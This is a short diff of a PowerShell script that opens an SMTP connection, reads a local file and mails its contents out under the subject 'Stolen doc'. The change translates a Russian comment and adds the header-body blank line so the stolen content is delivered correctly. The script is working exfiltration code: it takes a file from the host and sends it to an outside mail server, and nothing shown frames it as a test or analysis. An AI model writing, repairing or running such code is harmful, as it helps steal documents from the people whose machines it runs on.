@@ -10,14 +10,14 @@ try {
     $writer = New-Object System.IO.StreamWriter($stream)
     $writer.AutoFlush = $true
 
-    # Проверяем приветствие сервера
-    $reader.ReadLine() | Out-Null 
+    $reader.ReadLine() | Out-Null # Greeting
     
     $writer.WriteLine("EHLO test")
     $writer.WriteLine("MAIL FROM:<a@a.com>")
     $writer.WriteLine("RCPT TO:<b@b.com>")
     $writer.WriteLine("DATA")
     $writer.WriteLine("Subject: Stolen doc")
+    $writer.WriteLine("") # Empty line between headers and body
     $writer.WriteLine((Get-Content $file))
     $writer.WriteLine(".")
     $writer.WriteLine("QUIT")
